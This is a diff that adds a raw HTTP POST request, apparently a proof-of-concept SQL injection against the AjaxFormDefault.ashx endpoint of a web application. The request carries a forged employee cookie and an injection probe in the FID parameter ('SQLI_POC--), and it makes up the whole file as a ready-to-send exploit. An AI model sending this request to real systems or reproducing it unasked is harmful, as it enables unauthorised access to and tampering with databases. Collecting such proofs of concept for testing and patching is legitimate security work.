@@ -1,0 +1,7 @@
+POST /m/Dingding/Ajax/AjaxFormDefault.ashx HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 41
+Cookie: UserCookie={"empId":"1"}
+
+action=getEditProductPic2&FID='SQLI_POC--
